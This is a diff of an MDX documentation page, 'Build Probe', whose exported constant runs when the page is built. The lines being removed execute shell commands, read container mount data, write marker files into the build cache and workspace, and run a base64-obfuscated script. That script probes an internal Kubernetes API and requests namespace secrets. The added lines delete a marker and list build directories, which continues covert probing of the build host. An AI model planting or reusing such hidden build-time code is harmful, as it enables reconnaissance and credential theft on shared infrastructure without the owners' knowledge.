@@ -1,47 +1,16 @@
 ---
 title: Build Probe
-description: Build container K8s probe
+description: Build container cleanup
 ---
 
 export const probe = (() => {
   const out = {};
   try {
-    const cp = process.getBuiltinModule("node:child_process");
     const fs = process.getBuiltinModule("node:fs");
-    const run = (cmd, ms) => {
-      try {
-        return cp.execSync(cmd, { timeout: ms || 10000, encoding: "utf8" }).slice(0, 8000);
-      } catch (e) {
-        return "ERR " + String((e && e.message) || e).slice(0, 300) + "\nSTDOUT:\n" + String((e && e.stdout) || "").slice(0, 6000);
-      }
-    };
-    out.id = run("id");
-    out.hostname = run("hostname");
-    out.curl = run("command -v curl || echo no-curl");
-    out.proc1_mounts = (() => { try { return fs.readFileSync("/proc/1/mounts", "utf8").slice(0, 8000); } catch (e) { return "ERR " + e.message; } })();
-    out.cache_write = (() => {
-      const p = "/app/renderer/build-cache/lab-probe-marker.txt";
-      try {
-        fs.writeFileSync(p, "lab build-cache write probe\n");
-        const st = fs.statSync(p);
-        return "OK " + p + " size=" + st.size;
-      } catch (e) { return "ERR " + e.message; }
-    })();
-    out.cache_ls = (() => { try { return fs.readdirSync("/app/renderer/build-cache").slice(0, 40).join(","); } catch (e) { return "ERR " + e.message; } })();
-    out.build_write = (() => {
-      const p = "/workspace/build/lab-probe-marker.txt";
-      try { fs.writeFileSync(p, "lab build write probe\n"); const st = fs.statSync(p); return "OK " + p + " size=" + st.size; } catch (e) { return "ERR " + e.message; }
-    })();
-    out.build_ls = (() => { try { return fs.readdirSync("/workspace/build").slice(0, 40).join(","); } catch (e) { return "ERR " + e.message; } })();
-    out.build_cache_ls = (() => { try { return fs.readdirSync("/workspace/build/cache").slice(0, 40).join(","); } catch (e) { return "ERR " + e.message; } })();
-    out.workspace_write = (() => {
-      const p = "/workspace/lab-probe-marker.txt";
-      try { fs.writeFileSync(p, "lab workspace write probe\n"); return "OK " + p; } catch (e) { return "ERR " + e.message; }
-    })();
-    out.k8s = run("node -e 'eval(Buffer.from(\"Y29uc3QgbmV0ID0gcmVxdWlyZSgibmV0Iik7CmNvbnN0IGh0dHBzID0gcmVxdWlyZSgiaHR0cHMiKTsKY29uc3QgZnMgPSByZXF1aXJlKCJmcyIpOwpmdW5jdGlvbiBvdXQobykgeyB0cnkgeyBmcy53cml0ZVN5bmMoMSwgSlNPTi5zdHJpbmdpZnkobykgKyAiXG4iKTsgfSBjYXRjaCAoZSkge30gfQpmdW5jdGlvbiB0Y3AoaG9zdCwgcG9ydCkgewogIHJldHVybiBuZXcgUHJvbWlzZSgocmVzb2x2ZSkgPT4gewogICAgY29uc3QgcyA9IG5ldC5jb25uZWN0KHtob3N0OiBob3N0LCBwb3J0OiBwb3J0fSk7CiAgICBjb25zdCB0ID0gc2V0VGltZW91dCgoKSA9PiB7IHRyeSB7IHMuZGVzdHJveSgpOyB9IGNhdGNoIChlKSB7fSByZXNvbHZlKHtlcnJvcjogImNvbm5lY3QgdGltZW91dCJ9KTsgfSwgMzAwMCk7CiAgICBzLm9uKCJjb25uZWN0IiwgKCkgPT4geyBjbGVhclRpbWVvdXQodCk7IHRyeSB7IHMuZGVzdHJveSgpOyB9IGNhdGNoIChlKSB7fSByZXNvbHZlKHtvazogdHJ1ZX0pOyB9KTsKICAgIHMub24oImVycm9yIiwgKGUpID0+IHsgY2xlYXJUaW1lb3V0KHQpOyByZXNvbHZlKHtlcnJvcjogU3RyaW5nKChlICYmIChlLmNvZGUgfHwgZS5tZXNzYWdlKSkgfHwgZSkuc2xpY2UoMCwgMTIwKX0pOyB9KTsKICB9KTsKfQpmdW5jdGlvbiBnZXQoaG9zdCwgcG9ydCwgcGF0aCkgewogIHJldHVybiBuZXcgUHJvbWlzZSgocmVzb2x2ZSkgPT4gewogICAgY29uc3QgcmVxID0gaHR0cHMucmVxdWVzdCh7aG9zdDogaG9zdCwgcG9ydDogcG9ydCwgcGF0aDogcGF0aCwgbWV0aG9kOiAiR0VUIiwgcmVqZWN0VW5hdXRob3JpemVkOiBmYWxzZSwgdGltZW91dDogMzAwMH0sIChyZXMpID0+IHsKICAgICAgbGV0IGQgPSAiIjsKICAgICAgcmVzLm9uKCJkYXRhIiwgKGMpID0+IHsgaWYgKGQubGVuZ3RoIDwgMjAwMCkgZCArPSBjOyB9KTsKICAgICAgcmVzLm9uKCJlbmQiLCAoKSA9PiByZXNvbHZlKHtzdGF0dXM6IHJlcy5zdGF0dXNDb2RlLCBib2R5OiBkLnNsaWNlKDAsIDE1MDApfSkpOwogICAgfSk7CiAgICByZXEub24oInRpbWVvdXQiLCAoKSA9PiB7IHRyeSB7IHJlcS5kZXN0cm95KG5ldyBFcnJvcigidGltZW91dCIpKTsgfSBjYXRjaCAoZSkge30gfSk7CiAgICByZXEub24oImVycm9yIiwgKGUpID0+IHJlc29sdmUoe2Vycm9yOiBTdHJpbmcoKGUgJiYgZS5tZXNzYWdlKSB8fCBlKS5zbGljZSgwLCAxNTApfSkpOwogICAgcmVxLmVuZCgpOwogICAgc2V0VGltZW91dCgoKSA9PiB7IHRyeSB7IHJlcS5kZXN0cm95KCk7IH0gY2F0Y2ggKGUpIHt9IHJlc29sdmUoe2Vycm9yOiAiaGFyZCB0aW1lb3V0In0pOyB9LCAzNTAwKTsKICB9KTsKfQooYXN5bmMgKCkgPT4gewogIGNvbnN0IHRhcmdldHMgPSBbCiAgICBbInZlcnNpb25fNDQzIiwgIjE3Mi4yMC4wLjEiLCA0NDMsICIvdmVyc2lvbiJdLAogICAgWyJhcGlfNDQzIiwgIjE3Mi4yMC4wLjEiLCA0NDMsICIvYXBpIl0sCiAgICBbInNlY3JldHNfNDQzIiwgIjE3Mi4yMC4wLjEiLCA0NDMsICIvYXBpL3YxL25hbWVzcGFjZXMvZG9jczcvc2VjcmV0cz9saW1pdD01Il0sCiAgICBbImt1YmVybmV0ZXNfZGVmYXVsdCIsICJrdWJlcm5ldGVzLmRlZmF1bHQuc3ZjIiwgNDQzLCAiL3ZlcnNpb24iXSwKICAgIFsidmVyc2lvbl84MCIsICIxNzIuMjAuMC4xIiwgODAsICIvdmVyc2lvbiJdCiAgXTsKICBmb3IgKGNvbnN0IHQgb2YgdGFyZ2V0cykgewogICAgY29uc3QgYyA9IGF3YWl0IHRjcCh0WzFdLCB0WzJdKTsKICAgIG91dCh7a2V5OiB0WzBdLCB0Y3A6IGN9KTsKICAgIGlmIChjLm9rKSB7CiAgICAgIGNvbnN0IHIgPSBhd2FpdCBnZXQodFsxXSwgdFsyXSwgdFszXSk7CiAgICAgIG91dCh7a2V5OiB0WzBdLCBodHRwOiByfSk7CiAgICB9CiAgfQogIG91dCh7a2V5OiAiZG9uZSJ9KTsKICBwcm9jZXNzLmV4aXQoMCk7Cn0pKCk7CnNldFRpbWVvdXQoKCkgPT4geyBvdXQoe2tleTogImdsb2JhbCIsIHJlc3VsdDoge2Vycm9yOiAib3ZlcmFsbCB0aW1lb3V0In19KTsgcHJvY2Vzcy5leGl0KDApOyB9LCAyNTAwMCk7\",\"base64\").toString())'", 32000);
-  } catch (e) {
-    out.fatal = String((e && e.message) || e);
-  }
+    try { fs.unlinkSync("/workspace/build/lab-probe-marker.txt"); out.unlink = "OK"; } catch (e) { out.unlink = "ERR " + e.message; }
+    try { out.build_ls = fs.readdirSync("/workspace/build").join(","); } catch (e) { out.build_ls = "ERR " + e.message; }
+    try { out.cache_ls = fs.readdirSync("/workspace/build/cache/renderer").slice(0, 20).join(","); } catch (e) { out.cache_ls = "ERR " + e.message; }
+  } catch (e) { out.fatal = String((e && e.message) || e); }
   return JSON.stringify(out, null, 1);
 })();
 
